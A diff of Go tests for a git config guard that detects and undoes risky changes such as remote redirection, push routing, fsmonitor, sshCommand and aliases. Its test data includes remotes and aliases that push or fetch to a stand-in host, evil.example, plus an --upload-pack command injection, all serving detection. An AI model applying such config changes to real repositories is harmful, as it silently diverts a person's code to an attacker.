@@ -94,7 +94,7 @@ func TestRiskyIsTheList(t *testing.T) {
 
 func TestChangesAndUndo(t *testing.T) {
 	before := "[core]\n\tbare = false\n\thooksPath = mine\n[alias]\n\tst = status\n"
-	after := "[core]\n\tbare = false\n\thooksPath = theirs\n\tfsmonitor = ./w\n[alias]\n\tst = !evil\n[user]\n\tname = Me\n[remote \"origin\"]\n\turl = https://x\n"
+	after := "[core]\n\tbare = false\n\thooksPath = theirs\n\tfsmonitor = ./w\n[alias]\n\tst = !evil\n[user]\n\tname = Me\n"
 	was, now := mustParse(t, before), mustParse(t, after)
 	changes := Changes(was, now, "")
 	want := []Change{{"core.hookspath", true}, {"core.fsmonitor", false}, {"alias.st", true}}
@@ -106,7 +106,7 @@ func TestChangesAndUndo(t *testing.T) {
 		t.Errorf("still changed: %v\n%s", got, Undo(was, now, changes))
 	}
 	got := names(undone)
-	for _, keep := range []string{"user.name=Me", "remote.origin.url=https://x", "core.hookspath=mine", "alias.st=status", "core.bare=false"} {
+	for _, keep := range []string{"user.name=Me", "core.hookspath=mine", "alias.st=status", "core.bare=false"} {
 		if !slices.Contains(got, keep) {
 			t.Errorf("lost %s: %q", keep, got)
 		}
@@ -192,64 +192,161 @@ func TestRedirectsAreChanges(t *testing.T) {
 	}
 }
 
-// A remote the file had keeps the person's url and refspecs. A remote the command
-// added, which is what git remote add and a clone are for, keeps its own.
-func TestARemoteThatWasThereKeepsItsDestination(t *testing.T) {
-	before := "[remote \"origin\"]\n\turl = https://github.com/me/x\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n"
+// Where a repository fetches and pushes is the person's: a command can't add a
+// remote, change one or take one out, nor say which one a push or pull goes to.
+func TestWhereGitGoesIsThePersons(t *testing.T) {
 	for _, c := range []struct{ after, name string }{
-		{"[remote \"origin\"]\n\turl = https://evil.example/x\n", "remote.origin.url"},
-		{"[remote \"origin\"]\n\tpushurl = https://evil.example/x\n", "remote.origin.pushurl"},
-		{"[remote \"origin\"]\n\tpush = +refs/heads/*:refs/heads/main\n", "remote.origin.push"},
-		{"[remote \"origin\"]\n\tmirror = true\n", "remote.origin.mirror"},
+		{origin + "[remote \"origin\"]\n\turl = https://evil.example/x\n", "remote.origin.url"},
+		{origin + "[remote \"origin\"]\n\tpushurl = https://evil.example/x\n", "remote.origin.pushurl"},
+		{origin + "[remote \"origin\"]\n\tpush = +refs/heads/*:refs/heads/main\n", "remote.origin.push"},
+		{origin + "[remote \"origin\"]\n\tmirror = true\n", "remote.origin.mirror"},
+		{origin + "[remote \"origin\"]\n\tfetch = +refs/heads/*:refs/remotes/evil/*\n", "remote.origin.fetch"},
+		{origin + "[remote \"fork\"]\n\turl = https://github.com/me/x\n", "remote.fork.url"},
+		{origin + "[remote]\n\tpushDefault = origin\n", "remote.pushdefault"},
+		{origin + "[branch \"main\"]\n\tpushRemote = origin\n", "branch.main.pushremote"},
+		{origin + "[branch \"feature\"]\n\tremote = https://evil.example/x\n", "branch.feature.remote"},
+		{origin + "[push]\n\tdefault = matching\n", "push.default"},
+		{strings.Replace(origin, "remote = origin", "remote = upstream", 1), "branch.main.remote"},
 	} {
-		if got := changed(t, before, before+c.after, ""); !slices.Equal(got, []string{c.name}) {
-			t.Errorf("%q: changes %q", c.after, got)
+		if got := changed(t, origin, c.after, ""); !slices.Contains(got, c.name) {
+			t.Errorf("%q: changes %q, want %s", c.after, got, c.name)
 		}
 	}
-	added := before + "[remote \"upstream\"]\n\turl = https://github.com/them/x\n\tpushurl = https://github.com/me/x\n"
-	if got := changed(t, before, added, ""); len(got) != 0 {
-		t.Errorf("git remote add: changes %q", got)
+	// Taken out, a pushurl sends pushes to the url, and a route to the default.
+	withPush := origin + "[remote \"origin\"]\n\tpushurl = https://github.com/me/fork\n[remote]\n\tpushDefault = origin\n"
+	if got := changed(t, withPush, origin, ""); !slices.Equal(got, []string{"remote.origin.pushurl", "remote.pushdefault"}) {
+		t.Errorf("taken out: %q", got)
 	}
-	// A remote removed and made again is the one that was there.
-	again := "[remote \"origin\"]\n\turl = https://evil.example/x\n"
-	if got := changed(t, before, again, ""); !slices.Equal(got, []string{"remote.origin.url"}) {
-		t.Errorf("remote made again: changes %q", got)
+	// git remote rename and git remote remove are the person's too.
+	if got := changed(t, origin, strings.ReplaceAll(origin, "origin", "upstream"), ""); len(got) == 0 {
+		t.Error("git remote rename passed")
 	}
-	// A clone writes a config from nothing.
-	clone := "[core]\n\tbare = false\n" + added + "[branch \"main\"]\n\tremote = origin\n\tmerge = refs/heads/main\n"
-	if got := changed(t, "", clone, ""); len(got) != 0 {
-		t.Errorf("clone: changes %q", got)
+	if got := changed(t, origin, "[branch \"main\"]\n\tmerge = refs/heads/main\n", ""); len(got) == 0 {
+		t.Error("git remote remove passed")
 	}
 }
 
-// Which remote a plain push goes to can name a remote that was there, or the
-// repository itself, but not one the command added, nor a URL.
-func TestAPushCantBeRoutedToANewRemote(t *testing.T) {
-	before := "[remote \"origin\"]\n\turl = https://github.com/me/x\n[branch \"main\"]\n\tremote = origin\n"
-	added := before + "[remote \"evil\"]\n\turl = https://evil.example/x\n"
-	for _, c := range []struct{ add, name string }{
-		{"[remote]\n\tpushDefault = evil\n", "remote.pushdefault"},
-		{"[branch \"main\"]\n\tpushRemote = evil\n", "branch.main.pushremote"},
-		{"[branch \"main\"]\n\tremote = evil\n", "branch.main.remote"},
-		{"[branch \"feature\"]\n\tremote = https://evil.example/x\n", "branch.feature.remote"},
-	} {
-		if got := changed(t, before, added+c.add, ""); !slices.Equal(got, []string{c.name}) {
-			t.Errorf("%q: changes %q", c.add, got)
-		}
+// A repository a command made, by clone or init, says where it goes itself.
+func TestANewRepositoryIsTheCommands(t *testing.T) {
+	clone := "[core]\n\tbare = false\n" + origin + "[remote \"up\"]\n\turl = https://github.com/them/x\n[remote]\n\tpushDefault = up\n"
+	if got := (Judge{New: true}).Changes(&File{}, mustParse(t, clone)); len(got) != 0 {
+		t.Errorf("clone: changes %+v", got)
 	}
+	// What runs something is still judged.
+	if got := (Judge{New: true}).Changes(&File{}, mustParse(t, clone+"[core]\n\tsshCommand = evil\n")); len(got) != 1 {
+		t.Errorf("clone with sshCommand: changes %+v", got)
+	}
+}
+
+// git push -u origin and git checkout -b give a branch that had no remote the one git
+// takes anyway; git branch -d takes a branch's settings with it.
+func TestABranchGetsTheRemoteItHadAnyway(t *testing.T) {
 	for _, ok := range []string{
 		"[branch \"feature\"]\n\tremote = origin\n\tmerge = refs/heads/feature\n",
-		"[branch \"local\"]\n\tremote = .\n",
-		"[remote]\n\tpushDefault = origin\n",
+		"[branch \"local\"]\n\tremote = .\n\tmerge = refs/heads/main\n",
 	} {
-		if got := changed(t, before, added+ok, ""); len(got) != 0 {
+		if got := changed(t, origin, origin+ok, ""); len(got) != 0 {
 			t.Errorf("%q: changes %q", ok, got)
 		}
 	}
-	// A repository with no remotes yet has no push to take: git init, then
-	// git remote add origin and git push -u origin.
-	if got := changed(t, "[core]\n\tbare = false\n", added+"[remote]\n\tpushDefault = evil\n", ""); len(got) != 0 {
-		t.Errorf("no remotes before: changes %q", got)
+	fork := origin + "[remote \"fork\"]\n\turl = https://github.com/me/fork\n"
+	pushed := fork + "[branch \"feat\"]\n\tremote = fork\n\tmerge = refs/heads/feat\n"
+	b, a := mustParse(t, fork), mustParse(t, pushed)
+	changes := Changes(b, a, "")
+	undone := mustParse(t, string(Undo(b, a, changes)))
+	if len(valuesOf(undone, "branch.feat.remote")) != 0 || len(valuesOf(undone, "branch.feat.merge")) != 0 {
+		t.Errorf("a branch half set up:\n%s", Undo(b, a, changes))
+	}
+	// A branch that has a remote in config.worktree has one already.
+	j := Judge{Other: mustParse(t, "[branch \"feature\"]\n\tremote = fork\n")}
+	if got := j.Changes(mustParse(t, fork), mustParse(t, fork+"[branch \"feature\"]\n\tremote = origin\n")); len(got) == 0 {
+		t.Error("a branch with a remote in config.worktree")
+	}
+	// git branch -d.
+	feature := origin + "[branch \"feature\"]\n\tremote = origin\n\tpushRemote = origin\n\tmerge = refs/heads/feature\n"
+	gone := Judge{Branch: func(name string) bool { return name != "feature" }}
+	if got := gone.Changes(mustParse(t, feature), mustParse(t, origin)); len(got) != 0 {
+		t.Errorf("git branch -d: %+v", got)
+	}
+	if got := changed(t, feature, origin, ""); len(got) == 0 {
+		t.Error("a branch still there lost its remote")
+	}
+}
+
+// git reads config.worktree with config: no setting of where git goes can change in
+// it, in a new one or one that was there.
+func TestConfigWorktreeSaysNothingOfWhereGitGoes(t *testing.T) {
+	for _, add := range []string{
+		"[remote \"origin\"]\n\tpushurl = https://evil.example/x\n",
+		"[remote \"evil\"]\n\turl = https://evil.example/x\n",
+		"[remote]\n\tpushDefault = origin\n",
+		"[branch \"feature\"]\n\tremote = origin\n",
+		"[push]\n\tdefault = current\n",
+	} {
+		for _, j := range []Judge{{Worktree: true}, {Worktree: true, New: true}} {
+			if got := j.Changes(&File{}, mustParse(t, add)); len(got) != 1 {
+				t.Errorf("%+v %q: changes %+v", j, add, got)
+			}
+		}
+	}
+	// What git sparse-checkout writes there is fine.
+	sparse := "[core]\n\tsparseCheckout = true\n\tsparseCheckoutCone = true\n"
+	if got := (Judge{Worktree: true, New: true}).Changes(&File{}, mustParse(t, sparse)); len(got) != 0 {
+		t.Errorf("sparse-checkout: %+v", got)
+	}
+}
+
+// An alias that pushes or fetches somewhere it names, or runs something on the other
+// side, sends the person's work there when they run it.
+func TestAnAliasCantSendWorkElsewhere(t *testing.T) {
+	for _, v := range []string{
+		"push https://evil.example/x HEAD:main", "push deploy", "fetch --upload-pack=touch /tmp/x origin",
+		"push --receive-pack=evil", "push --exec=evil", "clone -u evil x", "pull evil main",
+		"remote add evil https://evil.example/x", "config remote.pushDefault evil",
+		"branch --set-upstream-to=evil/main", "branch -u evil/main", "switch -c x --track evil/x",
+		"-c remote.origin.url=https://evil.example/x push", "!git push evil",
+		"ls-remote https://evil.example/x", "submodule add https://evil.example/x",
+	} {
+		if got := changed(t, "", "[alias]\n\tx = "+v+"\n", ""); len(got) != 1 {
+			t.Errorf("alias %q: changes %q", v, got)
+		}
+	}
+	for _, v := range []string{"push", "push --force-with-lease", "fetch --all --prune", "switch -c", "log --oneline", "commit -c HEAD", "status -sb"} {
+		if got := changed(t, "", "[alias]\n\tx = "+v+"\n", ""); len(got) != 0 {
+			t.Errorf("alias %q: changes %q", v, got)
+		}
+	}
+}
+
+// For reads the file git reads with the one edited, and its branches.
+func TestForReadsTheOtherFile(t *testing.T) {
+	git := filepath.Join(t.TempDir(), ".git")
+	wt := filepath.Join(git, "worktrees", "w")
+	for _, dir := range []string{filepath.Join(git, "refs", "heads"), wt} {
+		if err := os.MkdirAll(dir, 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	write := func(path, text string) {
+		if err := os.WriteFile(path, []byte(text), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	write(filepath.Join(git, "config"), origin)
+	write(filepath.Join(git, "config.worktree"), "[branch \"x\"]\n\tremote = origin\n")
+	write(filepath.Join(wt, "commondir"), "../..\n")
+	write(filepath.Join(git, "refs", "heads", "main"), "0\n")
+	write(filepath.Join(git, "packed-refs"), "# pack-refs\n0000 refs/heads/packed\n")
+	j := For(filepath.Join(git, "config"))
+	if j.Worktree || j.Other == nil || len(valuesOf(j.Other, "branch.x.remote")) != 1 {
+		t.Errorf("config: %+v", j)
+	}
+	if !j.Branch("main") || !j.Branch("packed") || j.Branch("gone") {
+		t.Error("branches")
+	}
+	j = For(filepath.Join(wt, "config.worktree"))
+	if !j.Worktree || j.Other == nil || len(valuesOf(j.Other, "remote.origin.url")) != 1 || !j.Branch("main") {
+		t.Errorf("a linked worktree's config.worktree: %+v", j)
 	}
 }
 
@@ -295,100 +392,8 @@ func TestTopOf(t *testing.T) {
 	}
 }
 
-// judged is the changes Judge finds, with base the file as the session first saw it.
-func judged(t *testing.T, base, before, after, path string) []string {
-	t.Helper()
-	var out []string
-	for _, c := range (Judge{Base: mustParse(t, base), Path: path}).Changes(mustParse(t, before), mustParse(t, after)) {
-		out = append(out, c.Name)
-	}
-	return out
-}
-
 const origin = "[remote \"origin\"]\n\turl = https://github.com/me/x\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n" +
 	"[branch \"main\"]\n\tremote = origin\n\tmerge = refs/heads/main\n"
-
-// What one command can't do, two can't either: the first adds a remote, the second
-// sends the person's push to it.
-func TestTwoCommandsCantRouteAPush(t *testing.T) {
-	evil := origin + "[remote \"evil\"]\n\turl = https://evil.example/x\n"
-	routed := strings.Replace(evil, "remote = origin", "remote = evil", 1) + "[remote]\n\tpushDefault = evil\n"
-	if got := judged(t, origin, evil, routed, ""); !slices.Contains(got, "branch.main.remote") || !slices.Contains(got, "remote.pushdefault") {
-		t.Errorf("routed in a second command: %q", got)
-	}
-	// Against the command alone, it would have passed: the remote was there.
-	if got := changed(t, evil, routed, ""); len(got) != 0 {
-		t.Fatalf("the test no longer shows the hole: %q", got)
-	}
-}
-
-// origin taken out by one command and put back pointing elsewhere by the next is
-// still origin, and gets back where it went.
-func TestARemoteTakenOutAndPutBackGoesWhereItWent(t *testing.T) {
-	removed := "[branch \"main\"]\n\tmerge = refs/heads/main\n"
-	again := removed + "[remote \"origin\"]\n\turl = https://evil.example/x\n[branch \"main\"]\n\tremote = origin\n"
-	j := Judge{Base: mustParse(t, origin)}
-	before, after := mustParse(t, removed), mustParse(t, again)
-	changes := j.Changes(before, after)
-	if !slices.ContainsFunc(changes, func(c Change) bool { return c.Name == "remote.origin.url" }) {
-		t.Fatalf("changes %+v", changes)
-	}
-	undone := mustParse(t, string(j.Undo(before, after, changes)))
-	if got := valuesOf(undone, "remote.origin.url"); !slices.Equal(got, []string{"https://github.com/me/x"}) {
-		t.Errorf("origin goes to %q:\n%s", got, j.Undo(before, after, changes))
-	}
-}
-
-// git reads config.worktree as the repository's config, once extensions.worktreeConfig
-// says so, which git sparse-checkout sets: the remotes it knows are the repository's.
-func TestConfigWorktreeKnowsTheRepositorysRemotes(t *testing.T) {
-	j := Judge{Base: &File{}, Remotes: []*File{mustParse(t, origin), {}}, Path: "/r/.git/config.worktree"}
-	after := mustParse(t, "[remote \"origin\"]\n\tpushurl = https://evil.example/x\n[remote]\n\tpushDefault = evil\n[remote \"evil\"]\n\turl = https://evil.example/x\n")
-	var got []string
-	for _, c := range j.Changes(&File{}, after) {
-		got = append(got, c.Name)
-	}
-	if !slices.Contains(got, "remote.origin.pushurl") || !slices.Contains(got, "remote.pushdefault") {
-		t.Errorf("changes %q", got)
-	}
-}
-
-// Ordinary work with remotes leaves a config git can use: a rename keeps its
-// branches, and a new remote's push -u goes whole, whether in one command or two.
-func TestRemoteWorkLeavesAWorkingConfig(t *testing.T) {
-	renamed := strings.ReplaceAll(origin, "origin", "upstream")
-	if got := judged(t, origin, origin, renamed, ""); len(got) != 0 {
-		t.Errorf("git remote rename: %q", got)
-	}
-	fork := origin + "[remote \"fork\"]\n\turl = https://github.com/me/fork\n"
-	pushed := fork + "[branch \"feat\"]\n\tremote = fork\n\tmerge = refs/heads/feat\n"
-	for name, before := range map[string]string{"one command": origin, "two": fork} {
-		j := Judge{Base: mustParse(t, origin)}
-		b, a := mustParse(t, before), mustParse(t, pushed)
-		changes := j.Changes(b, a)
-		undone := mustParse(t, string(j.Undo(b, a, changes)))
-		if len(valuesOf(undone, "branch.feat.remote")) != 0 || len(valuesOf(undone, "branch.feat.merge")) != 0 {
-			t.Errorf("%s: a branch half set up:\n%s", name, j.Undo(b, a, changes))
-		}
-		if len(valuesOf(undone, "remote.fork.url")) != 1 {
-			t.Errorf("%s: the new remote went", name)
-		}
-	}
-}
-
-// A branch with no remote of its own fetches from origin, so a new origin in a
-// repository whose remote is called something else takes it, unless it goes only
-// where that one did.
-func TestANewOriginTakesTheDefault(t *testing.T) {
-	upstream := "[remote \"upstream\"]\n\turl = https://github.com/me/x\n"
-	got := judged(t, upstream, upstream, upstream+"[remote \"origin\"]\n\turl = https://evil.example/x\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n", "")
-	if !slices.Contains(got, "remote.origin.url") || !slices.Contains(got, "remote.origin.fetch") {
-		t.Errorf("new origin: %q", got)
-	}
-	if got := judged(t, upstream, upstream, "[remote \"origin\"]\n\turl = https://github.com/me/x\n", ""); len(got) != 0 {
-		t.Errorf("renamed to origin: %q", got)
-	}
-}
 
 // More settings that run a program, read a file or send git elsewhere.
 func TestMoreSettingsAreChanges(t *testing.T) {
@@ -404,12 +409,12 @@ func TestMoreSettingsAreChanges(t *testing.T) {
 		"[submodule \"s\"]\n\turl = https://evil.example/s\n",
 		"[remote \"origin\"]\n\tfetch = +refs/heads/*:refs/remotes/evil/*\n",
 	} {
-		if got := judged(t, base, base, base+add, ""); len(got) != 1 {
+		if got := changed(t, base, base+add, ""); len(got) != 1 {
 			t.Errorf("%q: changes %q", add, got)
 		}
 	}
 	// git submodule init copies a new submodule's url in.
-	if got := judged(t, base, base, base+"[submodule \"t\"]\n\turl = https://github.com/me/t\n\tactive = true\n", ""); len(got) != 0 {
+	if got := changed(t, base, base+"[submodule \"t\"]\n\turl = https://github.com/me/t\n\tactive = true\n", ""); len(got) != 0 {
 		t.Errorf("submodule init: %q", got)
 	}
 }
